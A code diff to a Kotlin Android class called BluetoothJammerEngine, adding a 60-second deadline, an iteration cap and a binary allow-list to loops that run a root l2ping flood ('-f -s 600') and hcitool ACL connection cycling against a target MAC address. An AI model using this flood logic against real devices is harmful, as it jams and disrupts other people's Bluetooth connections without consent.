@@ -290,7 +290,10 @@ class BluetoothJammerEngine(private val context: Context) {
     private suspend fun l2pingFlood(l2ping: String, address: String, workerId: Int) {
         val safeBin = requireSafeBinary(l2ping)
         val safeMac = requireSafeMac(address)
-        while (coroutineContext.isActive && isRunning) {
+        val deadlineMs = System.currentTimeMillis() + 60_000L
+        var iterations = 0
+        while (coroutineContext.isActive && isRunning && iterations < 60 && System.currentTimeMillis() < deadlineMs) {
+            iterations++
             rootBursts.incrementAndGet()
             val p = runCatching {
                 ProcessBuilder("su", "-c", "timeout 2 $safeBin -f -s 600 $safeMac")
@@ -311,7 +314,10 @@ class BluetoothJammerEngine(private val context: Context) {
     private suspend fun aclCycling(hcitool: String, address: String) {
         val safeBin = requireSafeBinary(hcitool)
         val safeMac = requireSafeMac(address)
-        while (coroutineContext.isActive && isRunning) {
+        val deadlineMs = System.currentTimeMillis() + 60_000L
+        var iterations = 0
+        while (coroutineContext.isActive && isRunning && iterations < 60 && System.currentTimeMillis() < deadlineMs) {
+            iterations++
             aclCycles.incrementAndGet()
             runCatching {
                 val p = ProcessBuilder(
@@ -336,6 +342,8 @@ class BluetoothJammerEngine(private val context: Context) {
     }
 
     private fun findBinary(name: String): String? {
+        val allowedBinaries = setOf("l2ping", "hcitool")
+        if (name !in allowedBinaries) return null
         listOf(
             "/system/xbin/$name",
             "/system/bin/$name",
